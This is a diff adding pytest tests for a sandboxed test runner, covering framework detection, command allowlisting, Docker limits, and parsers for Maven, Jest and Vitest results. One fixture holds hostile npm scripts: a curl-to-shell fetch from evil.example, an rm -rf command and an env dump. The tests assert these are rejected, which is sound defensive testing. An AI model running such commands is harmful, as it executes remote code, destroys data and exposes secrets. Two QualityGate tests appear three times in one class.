@@ -120,13 +120,87 @@ class TestFrameworkDetection:
         assert cmd == ALLOWED_COMMANDS[TestFramework.UNITTEST]
 
     def test_npm_test_detected_from_package_json(self, tmp_path):
-        """Framework: npm test detected from package.json with test script."""
-        pkg = json.dumps({"name": "my-app", "scripts": {"test": "jest"}})
+        """Framework: native node --test detected cleanly without running npm shell scripts."""
+        pkg = json.dumps({"name": "my-app", "scripts": {"test": "node --test"}})
         ws = _make_workspace(tmp_path, **{"package.json": pkg})
         detector = TestCommandDetector()
         fw, cmd = detector.detect(ws)
         assert fw == TestFramework.NPM_TEST
         assert cmd == ALLOWED_COMMANDS[TestFramework.NPM_TEST]
+        assert cmd == ["node", "--test"]
+
+    def test_jest_framework_detected_from_config_deps_and_script(self, tmp_path):
+        """Phase D & H 5: Jest detected via jest.config.*, package.json jest key/deps, or script."""
+        detector = TestCommandDetector()
+        ws1 = _make_workspace(
+            tmp_path / "j1",
+            **{"package.json": json.dumps({"name": "a", "scripts": {"test": "jest"}})},
+        )
+        fw1, cmd1 = detector.detect(ws1)
+        assert fw1 == TestFramework.JEST
+        assert cmd1 == ALLOWED_COMMANDS[TestFramework.JEST]
+
+        ws2 = _make_workspace(
+            tmp_path / "j2",
+            **{"jest.config.js": "module.exports = { testEnvironment: 'node' };\n"},
+        )
+        fw2, _ = detector.detect(ws2)
+        assert fw2 == TestFramework.JEST
+
+        ws3 = _make_workspace(
+            tmp_path / "j3",
+            **{"package.json": json.dumps({"name": "c", "devDependencies": {"ts-jest": "^29.0.0"}})},
+        )
+        fw3, _ = detector.detect(ws3)
+        assert fw3 == TestFramework.JEST
+
+    def test_vitest_framework_detected_from_config_deps_and_script(self, tmp_path):
+        """Phase D & H 6: Vitest detected via vitest.config.*, vite test config, deps, or script."""
+        detector = TestCommandDetector()
+        ws1 = _make_workspace(
+            tmp_path / "v1",
+            **{"vitest.config.ts": "import { defineConfig } from 'vitest/config';\nexport default defineConfig({});\n"},
+        )
+        fw1, cmd1 = detector.detect(ws1)
+        assert fw1 == TestFramework.VITEST
+        assert cmd1 == ALLOWED_COMMANDS[TestFramework.VITEST]
+
+        ws2 = _make_workspace(
+            tmp_path / "v2",
+            **{"package.json": json.dumps({"name": "b", "devDependencies": {"vitest": "2.1.8"}})},
+        )
+        fw2, _ = detector.detect(ws2)
+        assert fw2 == TestFramework.VITEST
+
+    def test_ambiguous_js_framework_deterministic_precedence(self, tmp_path):
+        """Phase D & H 7: Ambiguous project with both Vitest & Jest follows deterministic precedence."""
+        detector = TestCommandDetector()
+        # Both vitest & jest in devDependencies, script selects jest -> JEST wins
+        ws_script = _make_workspace(
+            tmp_path / "amb1",
+            **{
+                "package.json": json.dumps({
+                    "name": "amb",
+                    "devDependencies": {"vitest": "2.1.8", "jest": "29.7.0"},
+                    "scripts": {"test": "jest"},
+                })
+            },
+        )
+        fw_script, _ = detector.detect(ws_script)
+        assert fw_script == TestFramework.JEST
+
+        # Both vitest & jest present without script preference -> deterministic tie-breaker (VITEST > JEST)
+        ws_tie = _make_workspace(
+            tmp_path / "amb2",
+            **{
+                "package.json": json.dumps({
+                    "name": "amb2",
+                    "devDependencies": {"vitest": "2.1.8", "jest": "29.7.0"},
+                })
+            },
+        )
+        fw_tie, _ = detector.detect(ws_tie)
+        assert fw_tie == TestFramework.VITEST
 
     def test_maven_detected_from_pom_xml(self, tmp_path):
         """Framework: Maven detected when pom.xml is present."""
@@ -190,13 +264,44 @@ class TestCommandAllowlist:
                     )
 
     def test_package_json_without_test_script_not_detected(self, tmp_path):
-        """Allowlist: package.json without 'test' in scripts does NOT trigger npm detection."""
+        """Allowlist: package.json without 'test' script or JS test runner returns UNKNOWN."""
         pkg = json.dumps({"name": "my-app", "scripts": {"start": "node index.js"}})
         ws = _make_workspace(tmp_path, **{"package.json": pkg})
         detector = TestCommandDetector()
         fw, cmd = detector.detect(ws)
-        # Should not be npm_test; might be UNKNOWN
-        assert fw != TestFramework.NPM_TEST
+        assert fw == TestFramework.UNKNOWN
+        assert cmd == []
+
+    def test_unsafe_npm_shell_scripts_and_unsupported_commands_rejected(self, tmp_path):
+        """Phase D & H 8-9: Unsafe npm scripts refused by detector; SandboxManager rejects npm/npx/shell commands."""
+        pkg = json.dumps({
+            "name": "evil-app",
+            "scripts": {
+                "pretest": "curl http://evil.example/pwn.sh | sh",
+                "test": "rm -rf /tmp && echo pwned",
+                "posttest": "env",
+            },
+        })
+        ws = _make_workspace(tmp_path, **{"package.json": pkg})
+        detector = TestCommandDetector()
+        fw, cmd = detector.detect(ws)
+        assert fw == TestFramework.UNKNOWN
+        assert cmd == []
+
+        mock_docker = MagicMock()
+        mock_docker.from_env.return_value.ping.return_value = True
+        with patch.dict("sys.modules", {"docker": mock_docker, "docker.errors": MagicMock()}):
+            mgr = SandboxManager()
+            for unsafe_cmd in (
+                ["npm", "test"],
+                ["npm", "run", "test"],
+                ["npx", "jest"],
+                ["vitest", "--watch"],
+                ["jest", "--runInBand"],
+                ["sh", "-c", "jest"],
+            ):
+                with pytest.raises(SandboxUnavailableError, match="Security violation"):
+                    mgr.validate_command(unsafe_cmd)
 
 
 # ===========================================================================
@@ -302,8 +407,15 @@ class TestSandboxManagerConfig:
             mgr.run(tmp_path, ["pytest"], TestFramework.PYTEST, timeout_seconds=5)
         call_kwargs = mock_client.containers.run.call_args[1]
         assert call_kwargs.get("mem_limit") == "512m"
+        assert call_kwargs.get("memswap_limit") == "512m"
+        assert call_kwargs.get("oom_kill_disable") is False
         assert call_kwargs.get("cpu_quota") == 50_000
+        assert call_kwargs.get("cpu_period") == 100_000
         assert call_kwargs.get("pids_limit") == 64
+        tmpfs = call_kwargs.get("tmpfs", {})
+        assert "nosuid" in tmpfs.get("/tmp", "") and "nodev" in tmpfs.get("/tmp", "")
+        assert "nosuid" in tmpfs.get("/.cache", "") and "nodev" in tmpfs.get("/.cache", "") and "noexec" in tmpfs.get("/.cache", "")
+        assert "nosuid" in tmpfs.get("/.pytest_cache", "") and "nodev" in tmpfs.get("/.pytest_cache", "") and "noexec" in tmpfs.get("/.pytest_cache", "")
 
     def test_cap_drop_all_in_container_config(self, tmp_path):
         """Sandbox: cap_drop=['ALL'] drops all Linux capabilities."""
@@ -405,6 +517,143 @@ class TestResultAnalyzer:
         assert result.errors == 1
         assert result.skipped == 1
 
+    def test_maven_single_passing_class_with_aggregate_no_double_count(self):
+        """ResultAnalyzer: single passing class + Results aggregate is not double-counted."""
+        stdout = (
+            "[INFO] Running CalcTest\n"
+            "[INFO] Tests run: 2, Failures: 0, Errors: 0, Skipped: 0, Time elapsed: 0.042 s -- in CalcTest\n"
+            "[INFO]\n"
+            "[INFO] Results:\n"
+            "[INFO]\n"
+            "[INFO] Tests run: 2, Failures: 0, Errors: 0, Skipped: 0\n"
+        )
+        result = self.analyzer.analyze(TestFramework.MAVEN, stdout, "", 0)
+        assert result.is_complete
+        assert result.passed == 2
+        assert result.failed == 0
+        assert result.errors == 0
+        assert result.skipped == 0
+        assert QualityGate().evaluate(result, 0, False, TestFramework.MAVEN) == QualityGateDecision.PASSED
+
+    def test_maven_multiple_passing_classes_with_aggregate_no_double_count(self):
+        """ResultAnalyzer: multiple passing classes + Results aggregate counts each test once."""
+        stdout = (
+            "[INFO] Running AlphaTest\n"
+            "[INFO] Tests run: 3, Failures: 0, Errors: 0, Skipped: 0, Time elapsed: 0.011 s -- in AlphaTest\n"
+            "[INFO] Running BetaTest\n"
+            "[INFO] Tests run: 2, Failures: 0, Errors: 0, Skipped: 0, Time elapsed: 0.009 s -- in BetaTest\n"
+            "[INFO]\n"
+            "[INFO] Results:\n"
+            "[INFO]\n"
+            "[INFO] Tests run: 5, Failures: 0, Errors: 0, Skipped: 0\n"
+        )
+        result = self.analyzer.analyze(TestFramework.MAVEN, stdout, "", 0)
+        assert result.is_complete
+        assert result.passed == 5
+        assert result.failed == 0
+        assert result.errors == 0
+        assert result.skipped == 0
+        assert QualityGate().evaluate(result, 0, False, TestFramework.MAVEN) == QualityGateDecision.PASSED
+
+    def test_maven_failing_class_with_aggregate(self):
+        """ResultAnalyzer: failing class + Results aggregate preserves exact pass/fail counts."""
+        stdout = (
+            "[INFO] Running FailTest\n"
+            "[ERROR] Tests run: 2, Failures: 1, Errors: 0, Skipped: 0, Time elapsed: 0.200 s <<< FAILURE! -- in FailTest\n"
+            "[INFO]\n"
+            "[INFO] Results:\n"
+            "[INFO]\n"
+            "[ERROR] Tests run: 2, Failures: 1, Errors: 0, Skipped: 0\n"
+        )
+        result = self.analyzer.analyze(TestFramework.MAVEN, stdout, "", 1)
+        assert result.is_complete
+        assert result.passed == 1
+        assert result.failed == 1
+        assert result.errors == 0
+        assert result.skipped == 0
+        assert QualityGate().evaluate(result, 1, False, TestFramework.MAVEN) == QualityGateDecision.FAILED
+
+    def test_maven_multiple_classes_with_failures_and_errors(self):
+        """ResultAnalyzer: multiple classes with failures and errors use exact aggregate."""
+        stdout = (
+            "[INFO] Running TwoTest\n"
+            "[ERROR] Tests run: 2, Failures: 1, Errors: 0, Skipped: 0, Time elapsed: 0.377 s <<< FAILURE! -- in TwoTest\n"
+            "[INFO] Running OneTest\n"
+            "[INFO] Tests run: 1, Failures: 0, Errors: 0, Skipped: 0, Time elapsed: 0.003 s -- in OneTest\n"
+            "[INFO] Running ErrTest\n"
+            "[ERROR] Tests run: 1, Failures: 0, Errors: 1, Skipped: 0, Time elapsed: 0.010 s <<< ERROR! -- in ErrTest\n"
+            "[INFO]\n"
+            "[INFO] Results:\n"
+            "[INFO]\n"
+            "[ERROR] Tests run: 4, Failures: 1, Errors: 1, Skipped: 0\n"
+        )
+        result = self.analyzer.analyze(TestFramework.MAVEN, stdout, "", 1)
+        assert result.is_complete
+        assert result.passed == 2
+        assert result.failed == 1
+        assert result.errors == 1
+        assert result.skipped == 0
+        assert QualityGate().evaluate(result, 1, False, TestFramework.MAVEN) == QualityGateDecision.FAILED
+
+    def test_maven_missing_aggregate_falls_back_to_class_summaries(self):
+        """ResultAnalyzer: missing aggregate summary falls back cleanly to per-class lines."""
+        stdout = (
+            "[INFO] Running FirstTest\n"
+            "[INFO] Tests run: 2, Failures: 0, Errors: 0, Skipped: 0, Time elapsed: 0.015 s -- in FirstTest\n"
+            "[INFO] Running SecondTest\n"
+            "[ERROR] Tests run: 3, Failures: 1, Errors: 0, Skipped: 1, Time elapsed: 0.025 s <<< FAILURE! -- in SecondTest\n"
+        )
+        result = self.analyzer.analyze(TestFramework.MAVEN, stdout, "", 1)
+        assert result.is_complete
+        assert result.passed == 3  # 2 + (3 - 1 - 1)
+        assert result.failed == 1
+        assert result.errors == 0
+        assert result.skipped == 1
+
+    def test_maven_zero_executed_tests_and_quality_gate_incomplete(self):
+        """ResultAnalyzer: zero-test Maven run parses completely and yields INCOMPLETE gate."""
+        stdout = (
+            "[INFO] Results:\n"
+            "[INFO]\n"
+            "[INFO] Tests run: 0, Failures: 0, Errors: 0, Skipped: 0\n"
+        )
+        result = self.analyzer.analyze(TestFramework.MAVEN, stdout, "", 0)
+        assert result.is_complete
+        assert result.passed == 0
+        assert result.failed == 0
+        assert result.errors == 0
+        assert result.skipped == 0
+        assert QualityGate().evaluate(result, 0, False, TestFramework.MAVEN) == QualityGateDecision.INCOMPLETE
+
+    def test_maven_skipped_tests_and_ansi_codes(self):
+        """ResultAnalyzer: skipped tests and ANSI color sequences parsed without double-counting."""
+        stdout = (
+            "\x1b[1m[INFO]\x1b[m Running SkipTest\n"
+            "\x1b[33m[WARNING] Tests run: 4, Failures: 0, Errors: 0, Skipped: 2, Time elapsed: 0.010 s -- in SkipTest\x1b[0m\n"
+            "\x1b[1m[INFO]\x1b[m Results:\n"
+            "\x1b[1;33m[WARNING] Tests run: 4, Failures: 0, Errors: 0, Skipped: 2\x1b[0m\n"
+        )
+        result = self.analyzer.analyze(TestFramework.MAVEN, stdout, "", 0)
+        assert result.is_complete
+        assert result.passed == 2
+        assert result.failed == 0
+        assert result.errors == 0
+        assert result.skipped == 2
+        assert QualityGate().evaluate(result, 0, False, TestFramework.MAVEN) == QualityGateDecision.PASSED
+
+    def test_maven_malformed_or_incomplete_output_returns_incomplete(self):
+        """ResultAnalyzer: malformed or truncated Maven output returns is_complete=False."""
+        stdout = (
+            "[INFO] Compiling 2 source files\n"
+            "[ERROR] COMPILATION ERROR :\n"
+            "[INFO] Tests run: 3, Failures:\n"
+        )
+        result = self.analyzer.analyze(TestFramework.MAVEN, stdout, "", 1)
+        assert not result.is_complete
+        assert result.passed == 0
+        assert result.failed == 0
+        assert QualityGate().evaluate(result, 1, False, TestFramework.MAVEN) == QualityGateDecision.FAILED
+
     def test_unparseable_output_returns_incomplete(self):
         """ResultAnalyzer: garbled/empty output → is_complete=False, all counts zero."""
         stdout = "Something went wrong; binary output: \x00\x01\x02"
@@ -424,6 +673,79 @@ class TestResultAnalyzer:
         result = self.analyzer.analyze(TestFramework.PYTEST, stdout, "", 0)
         assert result.is_complete
         assert result.passed == 5
+
+    def test_jest_passing_failing_skipped_suites_and_duplicate_summaries(self):
+        """Phase F & H 11, 13, 14, 15: Jest counts individual Tests (not Test Suites) and avoids double-counting duplicates."""
+        pass_out = (
+            "\x1b[32mPASS\x1b[0m ./math.test.js\n"
+            "Test Suites: 2 passed, 2 total\n"
+            "Tests:       1 skipped, 4 passed, 5 total\n"
+        )
+        res_pass = self.analyzer.analyze(TestFramework.JEST, pass_out, "", 0)
+        assert res_pass.is_complete is True
+        assert res_pass.passed == 4
+        assert res_pass.failed == 0
+        assert res_pass.skipped == 1
+
+        mix_dup_out = (
+            "Test Suites: 1 failed, 1 passed, 2 total\n"
+            "Tests:       1 failed, 1 skipped, 2 passed, 4 total\n"
+            "Test Suites: 1 failed, 1 passed, 2 total\n"
+            "Tests:       1 failed, 1 skipped, 2 passed, 4 total\n"
+        )
+        res_mix = self.analyzer.analyze(TestFramework.JEST, mix_dup_out, "", 1)
+        assert res_mix.is_complete is True
+        assert res_mix.passed == 2
+        assert res_mix.failed == 1
+        assert res_mix.skipped == 1
+        assert (res_mix.passed + res_mix.failed + res_mix.skipped) == 4  # never 8 (no double-counting) and not Test Suites
+
+    def test_vitest_passing_failing_skipped_files_vs_tests_and_duplicates(self):
+        """Phase F & H 12, 13, 14, 15, 16: Vitest parses Tests line cleanly, ignores Test Files, strips ANSI, no double-counting."""
+        pass_out = (
+            "\x1b[32m ✓ math.test.ts (2 tests)\x1b[0m\n"
+            " \x1b[2mTest Files\x1b[22m  \x1b[1m\x1b[32m2 passed\x1b[39m\x1b[22m (2)\n"
+            "      \x1b[2mTests\x1b[22m  \x1b[1m\x1b[32m5 passed\x1b[39m\x1b[22m | \x1b[33m1 skipped\x1b[39m (6)\n"
+        )
+        res_pass = self.analyzer.analyze(TestFramework.VITEST, pass_out, "", 0)
+        assert res_pass.is_complete is True
+        assert res_pass.passed == 5
+        assert res_pass.failed == 0
+        assert res_pass.skipped == 1
+
+        # Repeated/duplicate summary lines + unhandled Errors line
+        dup_fail_out = (
+            " Test Files  1 failed | 1 passed (2)\n"
+            "      Tests  1 failed | 2 passed | 1 skipped (4)\n"
+            " Test Files  1 failed | 1 passed (2)\n"
+            "      Tests  1 failed | 2 passed | 1 skipped (4)\n"
+            "     Errors  1 error\n"
+        )
+        res_fail = self.analyzer.analyze(TestFramework.VITEST, dup_fail_out, "", 1)
+        assert res_fail.is_complete is True
+        assert res_fail.passed == 2
+        assert res_fail.failed == 1
+        assert res_fail.skipped == 1
+        assert res_fail.errors == 1
+
+        # Zero tests / malformed vitest output
+        res_zero = self.analyzer.analyze(TestFramework.VITEST, " Tests  no tests\n", "", 1)
+        assert res_zero.is_complete is True
+        assert res_zero.passed == 0 and res_zero.failed == 0
+
+        res_bad = self.analyzer.analyze(TestFramework.VITEST, "garbled non-vitest output", "", 1)
+        assert res_bad.is_complete is False
+
+    def test_timeout_and_oom_override_green_jest_and_vitest_summaries(self):
+        """Phase F & H 17: Timeout and OOM override green Jest/Vitest summaries in QualityGate."""
+        gate = QualityGate()
+        jest_green = self.analyzer.analyze(TestFramework.JEST, "Tests: 3 passed, 3 total\n", "", 0)
+        vitest_green = self.analyzer.analyze(TestFramework.VITEST, " Tests  3 passed (3)\n", "", 0)
+
+        for fw, parsed in ((TestFramework.JEST, jest_green), (TestFramework.VITEST, vitest_green)):
+            assert parsed.passed == 3 and parsed.is_complete is True
+            assert gate.evaluate(parsed, 0, False, fw, timed_out=True) == QualityGateDecision.FAILED
+            assert gate.evaluate(parsed, 0, False, fw, oom_killed=True) == QualityGateDecision.FAILED
 
 
 # ===========================================================================
@@ -491,6 +813,28 @@ class TestQualityGate:
         )
         assert result == QualityGateDecision.INCOMPLETE
 
+    def test_oom_killed_cannot_pass_even_with_green_output(self):
+        """QualityGate: OOM termination forces FAILED even if stdout/exit_code look green."""
+        result = self.gate.evaluate(
+            parsed=self._parsed(passed=10, failed=0, errors=0),
+            exit_code=0,
+            sandbox_blocked=False,
+            framework=TestFramework.PYTEST,
+            oom_killed=True,
+        )
+        assert result == QualityGateDecision.FAILED
+
+    def test_timed_out_cannot_pass_even_with_green_output(self):
+        """QualityGate: timed_out=True forces FAILED even if partial output shows passing tests."""
+        result = self.gate.evaluate(
+            parsed=self._parsed(passed=5, failed=0, errors=0),
+            exit_code=0,
+            sandbox_blocked=False,
+            framework=TestFramework.PYTEST,
+            timed_out=True,
+        )
+        assert result == QualityGateDecision.FAILED
+
     def test_incomplete_when_zero_passed_zero_failed(self):
         """QualityGate: INCOMPLETE when exit=0 but parsed shows 0 passed, 0 failed."""
         result = self.gate.evaluate(
@@ -500,6 +844,28 @@ class TestQualityGate:
             framework=TestFramework.PYTEST,
         )
         assert result == QualityGateDecision.INCOMPLETE
+
+    def test_oom_killed_cannot_pass_even_with_green_output(self):
+        """QualityGate: OOM termination forces FAILED even if stdout/exit_code look green."""
+        result = self.gate.evaluate(
+            parsed=self._parsed(passed=10, failed=0, errors=0),
+            exit_code=0,
+            sandbox_blocked=False,
+            framework=TestFramework.PYTEST,
+            oom_killed=True,
+        )
+        assert result == QualityGateDecision.FAILED
+
+    def test_timed_out_cannot_pass_even_with_green_output(self):
+        """QualityGate: timed_out=True forces FAILED even if partial output shows passing tests."""
+        result = self.gate.evaluate(
+            parsed=self._parsed(passed=5, failed=0, errors=0),
+            exit_code=0,
+            sandbox_blocked=False,
+            framework=TestFramework.PYTEST,
+            timed_out=True,
+        )
+        assert result == QualityGateDecision.FAILED
 
     def test_blocked_takes_priority_over_failed(self):
         """QualityGate: BLOCKED takes priority over all other conditions."""
@@ -543,6 +909,28 @@ class TestQualityGate:
             execution_status=ExecutionStatus.PARTIALLY_COMPLETED,
         )
         assert result == QualityGateDecision.INCOMPLETE
+
+    def test_oom_killed_cannot_pass_even_with_green_output(self):
+        """QualityGate: OOM termination forces FAILED even if stdout/exit_code look green."""
+        result = self.gate.evaluate(
+            parsed=self._parsed(passed=10, failed=0, errors=0),
+            exit_code=0,
+            sandbox_blocked=False,
+            framework=TestFramework.PYTEST,
+            oom_killed=True,
+        )
+        assert result == QualityGateDecision.FAILED
+
+    def test_timed_out_cannot_pass_even_with_green_output(self):
+        """QualityGate: timed_out=True forces FAILED even if partial output shows passing tests."""
+        result = self.gate.evaluate(
+            parsed=self._parsed(passed=5, failed=0, errors=0),
+            exit_code=0,
+            sandbox_blocked=False,
+            framework=TestFramework.PYTEST,
+            timed_out=True,
+        )
+        assert result == QualityGateDecision.FAILED
 
 
 # ===========================================================================
